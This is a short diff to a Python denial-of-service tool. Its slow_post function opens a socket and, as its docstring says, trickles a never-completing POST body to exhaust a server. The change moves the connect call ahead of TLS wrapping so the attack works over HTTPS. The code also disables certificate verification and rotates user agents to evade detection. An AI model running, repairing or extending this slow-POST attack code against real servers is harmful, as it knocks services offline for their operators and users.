@@ -56,12 +56,12 @@ def slow_post(ip, port, delay=DEFAULT_DELAY):
     """Open one connection and trickle a never-completing POST body."""
     sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     sock.settimeout(10)
+    sock.connect((ip, port))
     if port == 443:
         ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
         ctx.check_hostname = False
         ctx.verify_mode = ssl.CERT_NONE
         sock = ctx.wrap_socket(sock, server_hostname=ip)
-    sock.connect((ip, port))
     user_agent = random.choice(USER_AGENTS).strip()
     body = ("POST / HTTP/1.1\r\nHost: " + ip + "\r\nUser-Agent: " + user_agent +
             "\r\nContent-Type: application/x-www-form-urlencoded\r\n" +
